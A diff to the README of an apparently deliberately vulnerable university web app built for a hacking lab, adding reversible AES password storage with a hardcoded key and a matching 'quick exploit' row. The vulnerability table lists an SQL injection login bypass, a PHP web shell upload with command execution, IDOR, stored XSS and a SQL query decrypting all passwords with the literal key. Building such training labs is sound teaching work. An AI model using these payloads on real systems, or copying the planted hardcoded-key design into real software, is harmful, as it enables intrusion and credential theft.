@@ -38,7 +38,7 @@ wsl --shutdown
 
 ## Seed accounts (lab-only)
 
-Roster: **10 students, 5 professors, 2 chairs** (17 users). Login is by **email**; passwords are stored as MD5 (crackable).
+Roster: **10 students, 5 professors, 2 chairs** (17 users). Login is by **email**; passwords are stored with **reversible AES encryption** (`HEX(AES_ENCRYPT(pw, key))`), key hardcoded in `unidesk/config/db.php` (`UNIDESK_PW_KEY`) — decryptable, not merely crackable.
 
 | Role | Email (login) | Password |
 |---|---|---|
@@ -76,6 +76,7 @@ The two **confidential** inquiries (student2, student4) are the IDOR targets.
 | Page / service | Vulnerability | Stage | Quick exploit |
 |---|---|---|---|
 | `login.php` | SQL injection | Web Proxies / Web Fundamentals | login `uid=' OR 1=1 -- ` (any password) |
+| `config/db.php` + `users.password` | Reversible password encryption (key in source) | Post-exploitation / loot | dump hex passwords via SQLi, read `UNIDESK_PW_KEY` from source, then `SELECT AES_DECRYPT(UNHEX(password),'un1desk-l3gacy-aes-key') FROM users;` |
 | `submit_project.php` | Unrestricted file upload | Payloads & Shell | upload `shell.php`, browse `/unidesk/uploads/projects/shell.php?c=id` |
 | `view_inquiry.php` | IDOR | Web Proxies | change `?id=` to read other students' confidential inquiries |
 | `inquiry_portal.php` | Stored XSS | Web Proxies | submit an inquiry whose subject is `<script>…</script>`; fires in the staff dashboard |
@@ -88,3 +89,4 @@ The two **confidential** inquiries (student2, student4) are the IDOR targets.
 
 - HTML comment in `login.php`: `backup_admin_portal.php` (hidden legacy page) and `dev@unidesk.local`.
 - `/var/backups/db_root_note.txt` holds the MySQL root password.
+- `unidesk/config/db.php` holds `UNIDESK_PW_KEY` — the AES key that decrypts every stored user password.
